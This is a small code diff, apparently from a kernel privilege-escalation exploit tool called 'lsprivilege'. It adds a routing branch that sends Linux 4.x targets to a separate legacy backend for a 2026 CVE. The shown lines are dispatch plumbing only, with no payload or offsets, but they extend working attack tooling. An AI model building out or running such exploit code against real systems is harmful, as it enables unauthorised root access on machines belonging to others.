@@ -14,6 +14,7 @@
 #endif
 
 #include "session/backend/cve_2026_43499_backend.hpp"
+#include "session/backend/cve_2026_43499_legacy419.hpp"
 
 #include "attack/ops.hpp"
 #include "attack/startup_diagnostics.hpp"
@@ -516,6 +517,9 @@ namespace lsprivilege::session::backend {
                                          const profile::kernel_offsets &decoded,
                                          const char *debug_dir, bool force_attack,
                                          VictimChain &chain) {
+        if (decoded.meta.kernel_major == 4) {
+            return run_legacy_419(session, decoded, debug_dir, force_attack);
+        }
         switch (run_setup(session, decoded, debug_dir, force_attack)) {
             case StageResult::Failed:
                 return StageResult::Failed;
